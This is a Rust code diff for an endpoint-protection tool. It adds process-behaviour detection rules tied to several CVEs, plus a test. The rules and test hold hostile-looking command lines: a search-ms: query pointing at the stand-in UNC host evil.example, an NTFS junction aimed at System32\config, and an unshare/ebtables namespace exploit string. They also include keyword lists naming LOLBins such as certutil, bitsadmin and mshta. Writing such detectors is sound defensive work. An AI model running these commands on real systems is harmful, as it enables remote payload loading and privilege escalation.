@@ -593,6 +593,47 @@ pub fn evaluate_process_risk_with_ancestors(
             );
         }
 
+        // CVE-2026-116928: Windows Search Indexer / Protocol Host spawning shell or LOLBin
+        let is_win_search = matches!(
+            p_name.as_str(),
+            "searchindexer.exe" | "searchprotocolhost.exe" | "searchfilterhost.exe"
+        );
+        if is_win_search && is_win_shell_or_lolbin {
+            return (
+                "Critical".to_string(),
+                format!(
+                    "ASR Behavioral Rule (CVE-2026-116928): Windows Search ({}) spawned shell/LOLBin ({})",
+                    p_raw, name
+                ),
+            );
+        }
+
+        // CVE-2026-65660: IIS / SharePoint worker (w3wp.exe) spawning shell or LOLBin
+        if p_name == "w3wp.exe" && is_win_shell_or_lolbin {
+            return (
+                "Critical".to_string(),
+                format!(
+                    "ASR Behavioral Rule (CVE-2026-65660): SharePoint/IIS worker ({}) spawned shell/LOLBin ({})",
+                    p_raw, name
+                ),
+            );
+        }
+
+        // CVE-2026-125350 & CVE-2026-87491: Chromium / Edge browser renderer spawning shell or LOLBin
+        let is_win_browser = matches!(
+            p_name.as_str(),
+            "chrome.exe" | "msedge.exe" | "brave.exe" | "opera.exe" | "vivaldi.exe"
+        );
+        if is_win_browser && is_win_shell_or_lolbin {
+            return (
+                "Critical".to_string(),
+                format!(
+                    "ASR Behavioral Rule (CVE-2026-125350 / CVE-2026-87491): Browser ({}) spawned shell/LOLBin ({})",
+                    p_raw, name
+                ),
+            );
+        }
+
         let is_linux_doc_or_pdf = matches!(
             p_name.as_str(),
             "soffice.bin"
@@ -603,6 +644,10 @@ pub fn evaluate_process_risk_with_ancestors(
                 | "atril"
                 | "qpdfview"
                 | "mupdf"
+        );
+        let is_linux_browser = matches!(
+            p_name.as_str(),
+            "chrome" | "chromium" | "chromium-browser" | "msedge" | "microsoft-edge" | "brave"
         );
         let is_linux_shell_or_net = matches!(
             c_name.as_str(),
@@ -622,13 +667,13 @@ pub fn evaluate_process_risk_with_ancestors(
                 | "pwsh.exe"
         );
 
-        if is_linux_doc_or_pdf && is_linux_shell_or_net {
+        if (is_linux_doc_or_pdf || is_linux_browser) && is_linux_shell_or_net {
             let has_suspect_payload = is_suspicious_reader_child(c_name.as_str(), &lower_cmd);
             if has_suspect_payload {
                 return (
                     "Critical".to_string(),
                     format!(
-                        "ASR Behavioral Rule: Document/PDF reader ({}) spawned shell/downloader ({}) with suspect payload",
+                        "ASR Behavioral Rule: Application ({}) spawned shell/downloader ({}) with suspect payload",
                         p_raw, name
                     ),
                 );
@@ -702,6 +747,19 @@ pub fn evaluate_process_risk(name: &str, exe_path: &str, cmd_line: &str) -> (Str
         );
     }
 
+    // Check 1b-early: Specific Linux namespace exploit targeting ebtables/AF_ALG (CVE-2026-53266 / CVE-2025-39964)
+    if lower_cmd.contains("unshare")
+        && (lower_cmd.contains("ebtables")
+            || lower_cmd.contains("ebt_snat")
+            || lower_cmd.contains("algif_"))
+    {
+        return (
+            "Critical".to_string(),
+            "ASR Behavioral Rule (CVE-2026-53266 / CVE-2025-39964): Unprivileged namespace exploit targeting ebtables/AF_ALG"
+                .to_string(),
+        );
+    }
+
     // Check 2: Suspicious command line payloads
     let is_ps_encoded = lower_name_is_powershell(&lower_name)
         && scanner::has_encoded_powershell_flag(&lower_cmd)
@@ -755,6 +813,71 @@ pub fn evaluate_process_risk(name: &str, exe_path: &str, cmd_line: &str) -> (Str
         return (
             "Critical".to_string(),
             "ASR Behavioral Rule: Suspicious WMI or Scheduled Task persistence execution"
+                .to_string(),
+        );
+    }
+
+    // Check 2c: CVE-2026-116928 (search-ms: UNC/shell abuse), CVE-2026-96951 (Windows Shell command injection),
+    // CVE-2026-81963 (Windows Update Stack junction/symlink LPE), and CVE-2026-53266 (ebtables unshare)
+    if lower_cmd.contains("search-ms:")
+        && (lower_cmd.contains("\\\\")
+            || lower_cmd.contains("%5c%5c")
+            || lower_cmd.contains("crumb=location:")
+            || lower_cmd.contains("powershell")
+            || lower_cmd.contains("cmd.exe")
+            || lower_cmd.contains("mshta"))
+    {
+        return (
+            "Critical".to_string(),
+            "ASR Behavioral Rule (CVE-2026-116928 / CVE-2026-96951): Malicious search-ms: URI or Windows Shell remote query detected"
+                .to_string(),
+        );
+    }
+
+    let is_junction_cmd = (lower_cmd.contains("mklink") && (lower_cmd.contains("/j") || lower_cmd.contains("/d")))
+        || (lower_cmd.contains("new-item") && (lower_cmd.contains("junction") || lower_cmd.contains("symboliclink")));
+    let targets_update_or_temp = lower_cmd.contains("\\windows\\temp")
+        || lower_cmd.contains("\\softwaredistribution")
+        || lower_cmd.contains("\\windows\\servicing")
+        || lower_cmd.contains("\\windows\\system32\\config")
+        || lower_cmd.contains("\\microsoft\\windows\\wer");
+    if is_junction_cmd && targets_update_or_temp {
+        return (
+            "Critical".to_string(),
+            "ASR Behavioral Rule (CVE-2026-81963): Suspicious NTFS junction/symlink targeting Windows Update Stack or Windows\\Temp"
+                .to_string(),
+        );
+    }
+
+    let has_shell_chain = lower_cmd.contains("&&") || lower_cmd.contains("||") || lower_cmd.contains("|");
+    let has_shell_inj_payload = lower_cmd.contains("mshta ")
+        || lower_cmd.contains("certutil ")
+        || lower_cmd.contains("bitsadmin ")
+        || lower_cmd.contains("iex(")
+        || lower_cmd.contains("invoke-expression")
+        || lower_cmd.contains("regsvr32 /s /n /u");
+    if has_shell_chain
+        && has_shell_inj_payload
+        && matches!(
+            lower_name.as_str(),
+            "explorer.exe" | "cmd.exe" | "rundll32.exe" | "powershell.exe" | "pwsh.exe"
+        )
+    {
+        return (
+            "Critical".to_string(),
+            "ASR Behavioral Rule (CVE-2026-96951): Windows Shell command-injection / chained LOLBin payload detected"
+                .to_string(),
+        );
+    }
+
+    if lower_cmd.contains("unshare")
+        && (lower_cmd.contains("ebtables")
+            || lower_cmd.contains("ebt_snat")
+            || lower_cmd.contains("algif_"))
+    {
+        return (
+            "Critical".to_string(),
+            "ASR Behavioral Rule (CVE-2026-53266 / CVE-2025-39964): Unprivileged namespace exploit targeting ebtables/AF_ALG"
                 .to_string(),
         );
     }
@@ -1459,5 +1582,64 @@ mod process_guard_tests {
                 "x64 Windows MEMORY_BASIC_INFORMATION layout must be 48 bytes"
             );
         }
+    }
+
+    #[test]
+    fn asr_detects_2026_search_sharepoint_browser_shell_junction_and_ebtables() {
+        // CVE-2026-116928: SearchIndexer.exe -> powershell.exe
+        let (lvl, reason) = evaluate_process_risk_with_ancestors(
+            "powershell.exe",
+            r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+            "powershell.exe -NoP",
+            &["SearchIndexer.exe".to_string()],
+        );
+        assert_eq!(lvl, "Critical");
+        assert!(reason.contains("CVE-2026-116928"));
+
+        // CVE-2026-65660: SharePoint w3wp.exe -> cmd.exe
+        let (lvl, reason) = evaluate_process_risk_with_ancestors(
+            "cmd.exe",
+            r"C:\Windows\System32\cmd.exe",
+            "cmd.exe /c whoami",
+            &["w3wp.exe".to_string()],
+        );
+        assert_eq!(lvl, "Critical");
+        assert!(reason.contains("CVE-2026-65660"));
+
+        // CVE-2026-125350 / CVE-2026-87491: msedge.exe -> mshta.exe
+        let (lvl, reason) = evaluate_process_risk_with_ancestors(
+            "mshta.exe",
+            r"C:\Windows\System32\mshta.exe",
+            "mshta.exe payload.hta",
+            &["msedge.exe".to_string()],
+        );
+        assert_eq!(lvl, "Critical");
+        assert!(reason.contains("CVE-2026-125350"));
+
+        // CVE-2026-116928 / CVE-2026-96951: search-ms: remote UNC query
+        let (lvl, _) = evaluate_process_risk(
+            "explorer.exe",
+            r"C:\Windows\explorer.exe",
+            r"explorer.exe search-ms:query=invoice&crumb=location:\\evil.example\share",
+        );
+        assert_eq!(lvl, "Critical");
+
+        // CVE-2026-81963: NTFS junction targeting Windows\Temp
+        let (lvl, reason) = evaluate_process_risk(
+            "cmd.exe",
+            r"C:\Windows\System32\cmd.exe",
+            r"cmd.exe /c mklink /J C:\Windows\Temp\stage C:\Windows\System32\config",
+        );
+        assert_eq!(lvl, "Critical");
+        assert!(reason.contains("CVE-2026-81963"));
+
+        // CVE-2026-53266: unshare + ebtables SNAT exploit
+        let (lvl, reason) = evaluate_process_risk(
+            "unshare",
+            "/usr/bin/unshare",
+            "unshare -Urn ebtables -t nat -A POSTROUTING -j snat",
+        );
+        assert_eq!(lvl, "Critical");
+        assert!(reason.contains("CVE-2026-53266"));
     }
 }
